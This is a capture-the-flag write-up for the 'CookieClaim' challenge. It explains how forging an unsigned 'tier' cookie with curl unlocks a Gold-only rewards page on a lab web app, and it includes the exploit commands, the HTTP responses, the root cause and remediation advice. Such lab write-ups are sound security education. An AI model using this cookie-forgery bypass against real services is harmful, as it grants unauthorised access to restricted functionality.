@@ -1,0 +1,162 @@
+# CookieClaim — BeanCraft Loyalty Tier Bypass
+
+**CTF Writeup | ThunderCipher Platform | Tanvi Vyas**
+
+---
+
+## Challenge Description
+
+BeanCraft Coffee launched a loyalty rewards website that tracks membership tiers directly through browser cookies.
+
+The application provides different rewards based on a user's membership tier. Gold members can access an exclusive rewards page at `/rewards`, while newly registered users start with Bronze membership.
+
+The objective is to access the Gold-only rewards page without legitimately upgrading the account.
+
+**Objective:** Bypass the membership authorization mechanism and retrieve the exclusive Gold member reward.
+
+---
+
+## Vulnerability Class
+
+**Client-Side Trust / Insecure Cookie-Based Authorization.**
+
+The application uses a plain, unsigned cookie named `tier` to store the user's membership level.
+
+Instead of validating the membership tier against a server-side database or authenticated session, the application trusts the value supplied by the client in subsequent requests.
+
+Since cookies can be modified by users, an attacker can change the membership value from `bronze` to `gold` and access restricted functionality without authorization.
+
+---
+
+## Methodology
+
+### 1. Recon
+
+The first step was to inspect the HTTP response headers to understand how the application handled membership information.
+
+```bash
+curl -I http://192.168.5.128
+```
+
+### Response
+
+```http
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.11.18
+Content-Type: text/html; charset=utf-8
+Set-Cookie: tier=bronze; Path=/
+```
+
+The most interesting part of the response was:
+
+```http
+Set-Cookie: tier=bronze; Path=/
+```
+
+This revealed that the application was assigning the membership tier through a cookie.
+
+The cookie contained a plain-text value (`bronze`) rather than an opaque session identifier or a cryptographically signed authorization token.
+
+This immediately suggested a potential client-side authorization vulnerability.
+
+### 2. Baseline Check as Bronze
+
+Before attempting exploitation, the default application behavior was tested.
+
+The initial request saved the cookie into `cookies.txt`:
+
+```bash
+curl -s -c cookies.txt http://192.168.5.128/
+```
+
+The rewards endpoint was then accessed using the saved cookie:
+
+```bash
+curl -s -b cookies.txt http://192.168.5.128/rewards
+```
+
+As expected, the application recognized the user as a Bronze member and did not provide access to the Gold-exclusive reward.
+
+This confirmed the expected access-control behavior under the default membership tier.
+
+### 3. Exploit — Forge the Membership Cookie
+
+The response headers revealed that the membership tier was stored in a client-controlled cookie.
+
+Since the cookie was unsigned and contained a plain-text value, there was no need for token decoding, cryptographic manipulation, or a legitimate membership upgrade.
+
+The next step was to manually modify the cookie value from `bronze` to `gold`.
+
+```bash
+curl -s -b "tier=gold" http://192.168.5.128/rewards
+```
+
+**Command breakdown:**
+
+- `-s` — Runs curl in silent mode.
+- `-b` — Sends a manually specified cookie with the HTTP request.
+- `tier=gold` — Supplies the application with a forged membership value.
+- `/rewards` — Requests the Gold-exclusive rewards endpoint.
+
+The request directly supplied the modified membership tier to the server.
+
+### 4. Proof of Exploitation
+
+The server rendered the Gold-only rewards page after receiving the forged cookie.
+
+Relevant response:
+
+```html
+
+<h2>Gold Member Rewards Vault</h2>
+
+<p>
+  Detected membership tier:
+  <span class="badge">GOLD</span>
+</p>
+
+<div class="flag-box">
+  Welcome, Gold Member! Here is your exclusive reward:
+  <strong>[REDACTED]</strong>
+</div>
+```
+
+The application accepted the client-supplied `tier=gold` value and granted access to functionality intended exclusively for Gold members.
+
+No legitimate membership upgrade, payment, or additional authorization was required.
+
+The vulnerability was successfully exploited.
+
+---
+
+## Flag
+
+Captured and verified by the platform, but withheld from this copy of the writeup:
+
+`[REDACTED]`
+
+---
+
+## Root Cause
+
+- Membership tier was stored in a plain, unsigned client-side cookie rather than being maintained as trusted server-side authorization state.
+
+- The server did not validate the supplied membership tier against the authenticated user's actual account information.
+
+- The application trusted the raw cookie value when deciding whether the user could access Gold-exclusive functionality.
+
+- Since clients can freely modify their own cookies, changing `tier=bronze` to `tier=gold` was sufficient to bypass the membership restriction.
+
+---
+
+## Remediation
+
+- Never use unsigned, client-controlled cookie values as the source of authorization decisions.
+
+- Store membership tiers, roles, and permissions server-side and retrieve them using the authenticated user's session.
+
+- Use an opaque session identifier in the browser cookie instead of directly exposing authorization-sensitive information.
+
+- If authorization claims must be stored client-side, use a cryptographically signed token, such as a properly validated JWT, and verify its signature and relevant claims on every request.
+
+- Enforce authorization checks on the server for every protected endpoint rather than relying on browser-side state.
